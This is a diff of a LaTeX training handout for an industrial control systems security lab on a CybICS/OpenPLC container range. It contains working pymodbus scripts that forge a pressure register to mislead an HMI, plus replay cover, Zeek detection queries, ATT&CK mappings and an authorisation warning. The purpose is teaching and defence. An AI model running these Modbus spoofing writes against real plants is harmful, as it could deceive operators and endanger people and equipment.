-pairs. For cover, replay that traffic at the application layer:
-restart the poll loop (\texttt{docker compose exec -d student python3
-/labs/scripts/modbus\_poll\_loop.py}) -- it sends the same FC3 reads
-you captured. Then, in shell~1, run the spoof:
+The capture holds the poll loop's FC~3 and FC~1 reads, the same shape
+as the HMI's. For cover, replay that traffic at the application layer:
+restart \texttt{modbus\_poll\_loop.py \&} -- it sends the same reads you
+captured. Then, in shell~1, run the spoof: write the HPT register faster
+than the process simulation rewrites it (every 20\,ms):
 \begin{lstlisting}[language=bash]
-docker compose exec student python3 - <<'PY'
-import time
+python3 - <<'PY'
 from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
+import time
+c = ModbusTcpClient("172.18.0.3", port=502); c.connect()
 t_end = time.time() + 30
 while time.time() < t_end:
-    c.write_coil(0, True,  slave=1)   # Motor ON  (process moves)
-    c.write_coil(1, False, slave=1)   # Lamp OFF  (operator sees "stopped")
+    c.write_register(1126, 75, device_id=1)   # HPT "75 bar": all normal
     time.sleep(0.02)
 c.close()
 print("spoof window done")
 PY
 \end{lstlisting}
-In shell~2, during the window, sample what an HMI polling the coils
+In shell~2, during the window, sample what an HMI reading the register
 would see:
 \begin{lstlisting}[language=bash]
-docker compose exec student python3 - <<'PY'
-import time
-from collections import Counter
+python3 - <<'PY'
 from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
+from collections import Counter
+import time
+c = ModbusTcpClient("172.18.0.3", port=502); c.connect()
 seen = Counter()
 for i in range(200):
-    seen[tuple(c.read_coils(0, count=2, slave=1).bits[:2])] += 1
+    seen[c.read_holding_registers(1126, count=1, device_id=1).registers[0]] += 1
     time.sleep(0.05)
-print("(Motor, Lamp) samples:", dict(seen))
+print("HPT values an HMI would read:", dict(seen))
 c.close()
 PY
 \end{lstlisting}
-\textit{What to look for:} the lie only half sticks. The ladder
-owns coil~1 (\texttt{Lamp := Motor} every scan), so your forged
-\texttt{Lamp=False} lives only from the FC5 until the next 20\,ms scan;
-with this loop the sampler sees \texttt{(True, False)} in roughly half
-the samples and \texttt{(True, True)} in the rest: an HMI polling the
-coils sees Lamp flicker. Cut the \texttt{sleep} to 1\,ms and the
-false view wins over 90\,\% of samples, at the price of several times
-as many notices. Record the counts and explain them: a write-based view
-spoof races logic that rewrites the output, so it is loud and never
-clean. A stable lie (real \textbf{T0832 Manipulation of View} / \textbf{T1692.002 Spoof
-Reporting Message}) needs either changed logic (Lab~02) or an attacker
-who answers the HMI's reads (man-in-the-middle or rogue server). The
-cover half did work: the replayed FC3 reads are indistinguishable from
-a normal poll (\textbf{T0820 Exploitation for Evasion} as cover) and
-slip past Zeek's write-only rule; only the FC5 writes raise notices.
+\textit{Observed:} \texttt{HPT values an HMI would read: \{75: 93, 179:
+107\}}. \textit{What to look for:} the lie only half sticks. The
+simulation owns the register (it writes the real pressure every 20\,ms),
+so your forged value lives only until its next update: the HMI's HPT
+flickers between 75 and the truth. Cut the \texttt{sleep} to
+\texttt{0.001} and the false value wins about 97\,\% of the samples
+(observed \texttt{\{75: 194, 179: 6\}}), at the price of many times as
+many notices. Record the counts and explain them: a write-based view
+spoof races whatever rewrites the value, so it is loud and never clean.
+A stable lie (real \textbf{T0832 Manipulation of View} /
+\textbf{T1692.002 Unauthorized Message: Reporting Message}) needs either
+changed logic (Lab~02) or an attacker who answers the HMI's reads
+(man-in-the-middle or rogue server). The cover half did work: the
+replayed reads are indistinguishable from a normal poll
+(\textbf{T0820 Exploitation for Evasion} as cover) and slip past Zeek's
+write-only rule; only the FC~6 writes raise notices. Stop the poll loop
+(\texttt{pkill -f modbus\_poll\_loop}).
+
+\smallskip
+Go further: CybICS challenges \emph{Man-in-the-Middle (MitM)} and
+\emph{Physics Never Lies} (\texttt{/ctf}).
 \end{stepbox}
 
 \begin{stepbox}{7 -- Detection reconciliation (tie offence to the blue team)}
 For each offensive action above, find its footprint in Zeek and build
-the attack$\to$detection table you will hand the SOC.
+the attack$\to$detection table you will hand the SOC. In the attacker
+terminal, \texttt{cd /labs/zeek-logs}:
 \begin{lstlisting}[language=bash]
-# All write requests Zeek saw (each write logs a REQ and a RESP line):
-docker compose exec zeek jq -c 'select(.pdu_type == "REQ")
-  | select(.func | test("WRITE"))
-  | {ts, orig: .["id.orig_h"], func}' modbus.log | head
-# First malicious write in human time (container clock is UTC):
-docker compose exec zeek sh -c 'jq -r "select(.note ==
-  \"ModbusWatch::Unsolicited_Write\") | .ts" notice.log | head -1 |
-  xargs -I{} date -u -d @{} +%H:%M:%S'
-# Read requests on record -- none of them raised a notice:
-docker compose exec zeek jq -c 'select(.pdu_type == "REQ")
-  | select(.func | test("READ"))' modbus.log | wc -l
+# Requests per master and function (each request also logs a RESP line):
+jq -r 'select(.pdu_type == "REQ") | [.["id.orig_h"], .func] | @tsv' \
+  modbus.log | sort | uniq -c
+# First malicious write in human time (UTC):
+jq -r 'select(.note == "ModbusWatch::Unsolicited_Write") | .ts | todate' \
+  notice.log | head -1
+# Masters Zeek has seen, in order of first appearance:
+jq -r '[(.ts | todate), .host, .device_type] | @tsv' known_modbus.log
 \end{lstlisting}
-\textit{What to look for:} writes (Steps 4--6) are all in
-\texttt{notice.log}; the replay reads (Step 6) appear only in
-\texttt{modbus.log} as \texttt{READ\_HOLDING\_REGISTERS} with \emph{no}
+\textit{What to look for:} every write (Steps 4--6) is in
+\texttt{notice.log}, all of them from \texttt{172.18.0.100}; the replay
+reads (Step~6) appear only in \texttt{modbus.log} as
+\texttt{READ\_HOLDING\_REGISTERS}/\texttt{READ\_COILS} with \emph{no}
 notice. \texttt{modbus.log} carries the function code, transaction ID
-and any exception, but not the coil address or value -- you cannot tell
-the Step-6 Lamp write from the Motor write in Zeek alone. Conclusion for the report: this sensor catches \emph{protocol
-abuse} (writes) but is blind to \emph{behavioural} attacks (replay,
-view manipulation that uses only reads). That gap is what you
-recommend closing.
+and any exception, but not the register address or value -- you cannot
+tell the Step-6 HPT write from the Step-4 STOP in Zeek alone. The one
+behavioural signal already there is \texttt{known\_modbus.log}: a fourth
+master appearing next to the three of Step~1. Conclusion for the report:
+this sensor catches \emph{protocol abuse} (writes) but is blind to
+\emph{behavioural} attacks (replay, view manipulation that uses only
+reads) unless someone alerts on that new master. That gap is what you
+recommend closing. Then, on the host, \texttt{./lab reset}.
 \end{stepbox}
 
 % ====================================================================
@@ -441,11 +509,11 @@ spine of the report.
 \toprule
 \textbf{Step} & \textbf{Action} & \textbf{ATT\&CK for ICS} & \textbf{Zeek detection} \\
 \midrule
-1 & Passive sniff / baseline      & T0842, T0840 & none (passive) \\
-2 & Low-rate port scan            & T0846        & conn.log flow burst \\
-3 & Fingerprint + FC enumeration  & T0888, T0846 & modbus.log reads only \\
-4 & Unauthorised coil write       & T1692.001, T0831 & notice: Unsolicited\_Write \\
-5 & Safety-logic defeat (sim.)    & T0858, T0880 & notice flood (FC5) \\
+1 & Passive capture / baseline    & T0842, T0840 & none (passive) \\
+2 & Host discovery + slow scan    & T0846        & conn.log flow burst (PLC only) \\
+3 & Fingerprint + FC enumeration  & T0888, T0846 & modbus.log reads; new master \\
+4 & Unauthorised STOP write       & T1692.001, T0831 & notice: Unsolicited\_Write \\
+5 & Manual mode, forced outputs, STOP defeated & T0836, T1692.001, T0831, T0880 & 3 notices (a); notice flood (b) \\
 6 & Replay + view spoof (partial) & T1692.002, T0832, T0820 & writes seen; replay missed \\
 \bottomrule
 \end{tabular}
@@ -456,26 +524,24 @@ spine of the report.
 
 \begin{notebox}
 \begin{itemize}[nosep]
-  \item \texttt{HTTP 000} / connection refused on \texttt{:8080} --
-        the PLC is still booting or \texttt{openplc-init} has not run.
-        Wait for the healthcheck, then re-run; if needed
-        \texttt{docker compose up -d openplc-init}.
-  \item \texttt{notice.log} empty after a write -- Zeek shares
-        OpenPLC's netns; if it crashed, \texttt{docker compose restart
-        zeek} and re-issue one write. Zeek needs \texttt{-C}
-        (checksum-ignore, already set) or it drops bridged frames.
-  \item \texttt{pymodbus} \texttt{slave} vs.\ \texttt{unit} keyword --
-        this stack pins \texttt{pymodbus 3.6.9}; use \texttt{slave=1}
-        (\texttt{unit=} is silently ignored).
-  \item \texttt{jq: command not found} -- the student container and
-        many hosts lack it; run it in \texttt{is-zeek} as shown.
-  \item Empty PCAP -- \texttt{tcpdump} needs \texttt{NET\_RAW}
-        (granted to \texttt{student}); confirm you captured on
-        \texttt{eth0} and that the poll loop was running.
-  \item Spoof shows only part of the time on the HMI -- expected: the
-        ladder rewrites Lamp every scan (Step~6). A shorter
-        \texttt{sleep} raises the false share but multiplies the
-        notices.
+  \item \texttt{HTTP 000} / connection refused on \texttt{:8080} -- the
+        lab is still starting. \texttt{./lab status} on the host;
+        \texttt{./lab check} must pass.
+  \item \texttt{notice.log} missing -- Zeek writes it with the first
+        notice; no write yet means no file. If Zeek itself is down,
+        \texttt{./lab status} shows it; \texttt{./lab reset} restarts
+        everything (and empties the logs).
+  \item \texttt{TypeError: ... unexpected keyword argument 'slave'} --
+        pymodbus~3.11 renamed it: use \texttt{device\_id=1}.
+  \item \texttt{s7-info} or \texttt{enip-info} prints nothing -- the
+        script's port rule did not match; give the port with
+        \texttt{-p} as shown (the S7 endpoint on 1102 needs a change to
+        the script: that is the CybICS challenge).
+  \item Empty PCAP in Step~6 -- capture on \texttt{eth0} while the poll
+        loop runs; the attacker terminal sees only its own traffic.
+  \item Plant does not recover after Step~5 -- expected: above
+        100\,bar the program never opens the valve again.
+        \texttt{./lab reset} (after Step~7).
 \end{itemize}
 \end{notebox}
 
@@ -483,37 +549,45 @@ spine of the report.
 \section*{Stretch goals}
 
 \begin{stepbox}{S1 -- Quiet your own attack (evasion vs.\ the rule)}
-Zeek's rule fires on \emph{any} FC5/6/15/16. Can you achieve the same
-process effect (Motor ON) using only function codes the rule ignores?
-You cannot -- coils require a write FC -- so instead reason about and
-\emph{document} what a behavioural rule would have to track (per-source
-write-rate, new-master detection, transaction-ID replay) to catch what
-the current rule misses. Propose the Zeek logic in prose.
+Zeek's rule fires on \emph{any} FC 5/6/15/16. Can you achieve the same
+process effect (compressor on, valve shut) using only function codes the
+rule ignores? Not over Modbus -- coils and registers need a write FC --
+but the PLC has other doors (Step~2). Without running it, reason about
+which of them a Modbus-only rule cannot see, then \emph{document} what a
+behavioural rule would have to track (per-source write rate, new-master
+detection, writes on any protocol to the PLC's memory) to catch what the
+current rule misses. Propose the Zeek logic in prose. Go further: CybICS
+challenges \emph{S7 Side Door} and \emph{DNP3 Side Door} (\texttt{/ctf}).
 \end{stepbox}
 
 \begin{stepbox}{S2 -- Pivot surface mapping}
-Enumerate the OPC UA anonymous endpoint (\texttt{opcua\_browse.py}) and
-the MQTT broker. The broker only shows traffic while something
-publishes, so run the publisher in a second shell:
+Read the edge gateway's MQTT topics (anonymous broker, retained
+values):
 \begin{lstlisting}[language=bash]
-docker compose exec student mosquitto_sub -h 172.28.0.12 -t '#' -v -C 3 -W 15
-docker compose exec student python3 /labs/scripts/mqtt_publish.py  # shell 2
+mosquitto_sub -h 172.18.0.30 -t 'cybics/#' -v -C 6 -W 15
 \end{lstlisting}
-Add both to the report as \emph{additional attack surface} with their
-own ATT\&CK mapping (T0846 discovery; for an unauthenticated MQTT
-broker, T1692.001 if it carried control topics). State why segmenting these
-off the PLC VLAN would reduce blast radius.
+\raggedright
+\textit{Observed:} \texttt{cybics/gateway/status online},
+\texttt{cybics/gst/pressure 189}, \texttt{cybics/hpt/pressure 81},
+\dots{} -- the plant state, readable by anyone on the network, and
+publishable next to the real values. Run it during the Step-6 spoof and
+the gateway republishes the forged \texttt{cybics/hpt/pressure 75}: a
+lie on one protocol travels on to every consumer downstream. Add the broker and the OPC UA
+server (Step~3) to the report as \emph{additional attack surface} with
+their own ATT\&CK mapping (T0846 discovery; for an unauthenticated
+broker carrying plant values, T1692.002 if a consumer trusts them). State
+why segmenting these off the PLC network would reduce blast radius.
 \end{stepbox}
 
 % ====================================================================
 \section*{Cleanup}
 
 \begin{stepbox}{Tear down the range}
+On the host, in \texttt{bachelor/labs/\_stack}:
 \begin{lstlisting}[language=bash]
-cd bachelor/labs/_stack && docker compose down -v
+./lab reset      # back to the start state (Zeek logs go, captures stay)
+./lab down       # or stop the lab altogether
 \end{lstlisting}
-\texttt{-v} drops the volumes so the plant resets to a clean,
-known-good state for the next engagement.
 \end{stepbox}
 
 % ====================================================================
@@ -523,9 +597,9 @@ Hand in a single PDF engagement report (5--8 pages) containing:
   \item \textbf{Executive summary} (half page, plain language: what you
         could do to the plant and why it matters).
   \item \textbf{Scope \& ROE} -- your signed Step-0 document.
-  \item \textbf{Reconnaissance findings} -- the nmap output (Step 2),
-        the FC enumeration and \texttt{modbus-discover} result
-        (Step 3), open services table.
+  \item \textbf{Reconnaissance findings} -- the baseline (Step 1), the
+        scan (Step 2), the fingerprints and FC enumeration (Step 3), an
+        open-services table.
   \item \textbf{Findings}, one per exploitation step (4--6), each with:
         title, the command run, the observed effect, the
         \textbf{ATT\&CK for ICS technique ID(s)}, a process-impact
@@ -535,9 +609,10 @@ Hand in a single PDF engagement report (5--8 pages) containing:
         detection-latency delta from Step 4 and the
         replay-was-missed observation from Step 7.
   \item \textbf{Prioritised recommendations} -- sized this-quarter /
-        this-year (e.g.\ deny-by-default on FC5/6/15/16 from
-        non-engineering hosts; behavioural replay detection;
-        segment OPC UA/MQTT off the control VLAN).
+        this-year (e.g.\ deny-by-default on FC 5/6/15/16 from hosts other
+        than the HMI; alert on a new Modbus master; close the PLC's
+        unused protocol doors; segment OPC UA/MQTT off the control
+        network).
   \item \textbf{Appendix} -- the PCAP excerpt and raw \texttt{notice.log}
         lines.
 \end{enumerate}
@@ -552,7 +627,7 @@ an ATT\&CK ID and a detection note does not earn full marks.
 \small
 \begin{itemize}[nosep]
   \item MITRE. \emph{ATT\&CK for ICS} knowledge base -- technique IDs
-        cited throughout (T08xx). Map every action you take.
+        cited throughout (T0xxx, T1692). Map every action you take.
   \item Dragos / Mandiant. \emph{PIPEDREAM / INCONTROLLER} reporting,
         2022 -- modular ICS attack framework targeting Modbus,
         OPC UA, Schneider, Omron. The real-world shape of Steps 4--6.
@@ -562,18 +637,20 @@ an ATT\&CK ID and a detection note does not earn full marks.
         devices; joint advisory underpinning the PIPEDREAM disclosure.
   \item Schneider Electric / NCCIC. \emph{TRITON/TRISIS} (2017)
         analysis -- the safety-logic attack Step 5 simulates.
+  \item CybICS, \url{https://github.com/CybICS-lab/CybICS} (v1.2.8, MIT)
+        -- the plant; its \texttt{training/} challenges go deeper.
 \end{itemize}
 \end{notebox}
 
 % ====================================================================
 \begin{warnbox}
 \textbf{Final authorisation reminder.} These commands are lawful here
-only because the target is a container you started on a private bridge
-on your own host, under a self-signed ROE that names exactly that
+only because the target is a lab you started on an internal network on
+your own computer, under a self-signed ROE that names exactly that
 scope. The instant the destination changes -- even to a friend's PLC,
 even with verbal permission -- you need a written, scoped engagement,
 a process engineer in the loop, and a reviewed safety case. For OT,
-\emph{Modbus has no undo} and a defeated interlock can injure people.
+\emph{Modbus has no undo} and a defeated protection can injure people.
 Offence without authorisation is not research; it is a crime.
 \end{warnbox}
 
